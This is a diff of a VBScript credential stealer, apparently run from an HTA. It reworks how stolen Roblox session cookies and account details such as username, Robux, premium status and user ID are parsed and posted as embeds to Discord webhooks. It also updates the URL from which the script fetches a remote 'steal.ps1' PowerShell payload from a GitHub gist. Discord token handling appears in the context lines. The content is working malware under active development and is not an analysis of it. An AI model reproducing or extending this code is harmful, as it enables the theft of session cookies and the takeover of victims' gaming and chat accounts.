@@ -43,15 +43,12 @@ If InStr(initData, "DISCORD|") > 0 Then
     Next
 End If
 
-' Roblox Cookie & Profile
+' Roblox Cookie
 If InStr(initData, "ROBLOX|") > 0 Then
     Dim lines2 : lines2 = Split(initData, vbCrLf)
     Dim l2
     For Each l2 In lines2
-        If InStr(l2, "ROBLOX|") = 1 Then
-            Dim ck : ck = Mid(l2, 9)
-            Call PostRobloxThread(ck, initData, WH)
-        End If
+        If InStr(l2, "ROBLOX|") = 1 Then Call PostRobloxLine(l2, WH, "")
     Next
 End If
 
@@ -59,10 +56,7 @@ If InStr(initData, "ROBLOXMS|") > 0 Then
     Dim lines3 : lines3 = Split(initData, vbCrLf)
     Dim l3
     For Each l3 In lines3
-        If InStr(l3, "ROBLOXMS|") = 1 Then
-            Dim ckMs : ckMs = Mid(l3, 11)
-            Call PostRobloxThread(ckMs, initData, WH)
-        End If
+        If InStr(l3, "ROBLOXMS|") = 1 Then Call PostRobloxLine(Replace(l3, "ROBLOXMS|", "ROBLOX|", 1, 1, 1), WH, " (GDK)")
     Next
 End If
 
@@ -100,10 +94,7 @@ Do
         Dim cLines2 : cLines2 = Split(cycleData, vbCrLf)
         Dim cl2
         For Each cl2 In cLines2
-            If InStr(cl2, "ROBLOX|") = 1 Then
-                Dim ck2 : ck2 = Mid(cl2, 9)
-                Call PostRobloxThread(ck2, cycleData, RE_WH)
-            End If
+            If InStr(cl2, "ROBLOX|") = 1 Then Call PostRobloxLine(cl2, RE_WH, " (re)")
         Next
     End If
 
@@ -111,10 +102,7 @@ Do
         Dim cLines3 : cLines3 = Split(cycleData, vbCrLf)
         Dim cl3
         For Each cl3 In cLines3
-            If InStr(cl3, "ROBLOXMS|") = 1 Then
-                Dim ckMs2 : ckMs2 = Mid(cl3, 11)
-                Call PostRobloxThread(ckMs2, cycleData, RE_WH)
-            End If
+            If InStr(cl3, "ROBLOXMS|") = 1 Then Call PostRobloxLine(Replace(cl3, "ROBLOXMS|", "ROBLOX|", 1, 1, 1), RE_WH, " (GDK re)")
         Next
     End If
 
@@ -129,42 +117,46 @@ Loop
 
 window.close()
 
-' --- Post Roblox Thread (Cookie + Profile together) ---
-Sub PostRobloxThread(cookie, allData, targetWH)
-    Dim thumb : thumb = ""
-    Dim whName : whName = "Roblox Hit"
-    Dim title : title = "Roblox Cookie"
-    Dim desc : desc = "**Cookie:**" & vbCrLf & cookie & vbCrLf & vbCrLf & "**PC:** " & PC
+' --- Roblox line: 11-field card if available, else raw cookie ---
+Sub PostRobloxLine(line, targetWH, tag)
+    Dim p : p = Split(line, "|")
 
-    ' Look for the matching profile line
-    If InStr(allData, "ROBLOXP|") > 0 Then
-        Dim pLines : pLines = Split(allData, vbCrLf)
-        Dim pl
-        For Each pl In pLines
-            If InStr(pl, "ROBLOXP|") = 1 Or InStr(pl, "ROBLOXPM|") = 1 Then
-                Dim p : p = Split(Replace(Replace(pl, "ROBLOXP|", ""), "ROBLOXPM|", ""), "|")
-                If UBound(p) >= 7 Then
-                    title = p(0) & " — " & p(1)
-                    whName = p(0) & " | Roblox"
-                    thumb = p(6)
-                    desc = "**Cookie:**" & vbCrLf & cookie & vbCrLf & vbCrLf & _
-                           "**Username:** " & p(0) & vbCrLf & _
-                           "**Display:** " & p(1) & vbCrLf & _
-                           "**User ID:** " & p(2) & vbCrLf & _
-                           "**Robux:** " & p(3) & vbCrLf & _
-                           "**Friends:** " & p(4) & vbCrLf & _
-                           "**Created:** " & p(5) & vbCrLf & _
-                           "**PC:** " & PC
-                    Exit For
-                End If
-            End If
-        Next
+    If UBound(p) >= 10 Then
+        Dim uName : uName = p(1)
+        Dim dName : dName = p(2)
+        Dim uid   : uid   = p(3)
+        Dim robux : robux = p(4)
+        Dim frnd  : frnd  = p(5)
+        Dim prem  : prem  = p(6)
+        Dim crt   : crt   = p(7)
+        Dim thumb : thumb = p(8)
+        Dim src   : src   = p(9)
+        Dim ck    : ck    = p(10)
+
+        Dim title : title = uName & " — " & dName & tag
+        Dim desc  : desc  = "**Cookie:**" & vbCrLf & ck & vbCrLf & vbCrLf & _
+                            "**Username:** " & uName & vbCrLf & _
+                            "**Display:** " & dName & vbCrLf & _
+                            "**User ID:** " & uid & vbCrLf & _
+                            "**Robux:** " & robux & vbCrLf & _
+                            "**Friends:** " & frnd & vbCrLf & _
+                            "**Premium:** " & prem & vbCrLf & _
+                            "**Created:** " & crt & vbCrLf & _
+                            "**Source:** " & src & vbCrLf & _
+                            "**PC:** " & PC
+
+        Dim profileUrl : profileUrl = "https://www.roblox.com/users/" & uid & "/profile"
+        Call PostEmbedFull(title, desc, 2263842, targetWH, profileUrl, thumb, uName & " | " & src)
+        Exit Sub
     End If
 
-    Call PostEmbedFull(title, desc, 2263842, targetWH, "", thumb, whName)
+    ' Legacy: ROBLOX|<raw cookie> — original working path
+    Dim rawCookie : rawCookie = Mid(line, 9)
+    Dim legacyDesc : legacyDesc = "**Cookie:**" & vbCrLf & rawCookie & vbCrLf & vbCrLf & "**PC:** " & PC
+    Call PostEmbedTo(":cookie: Roblox Cookie" & tag, legacyDesc, 10181046, targetWH)
 End Sub
 
-' --- Embed with thumbnail + webhook override ---
+' --- Embed with thumbnail + url + webhook override ---
 Sub PostEmbedFull(t, d, c, targetWH, url, thumb, whName)
     Dim DQ : DQ = Chr(34)
     Dim j : j = "{" & DQ & "username" & DQ & ":" & DQ & Ej(whName) & DQ & ","
@@ -193,7 +185,7 @@ Function ExtractData()
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/6d569bd4235a4747b841e0ceed395fb54b19dfa0/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/456dbe1aa8302aa13638ec816d11624818472da6/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
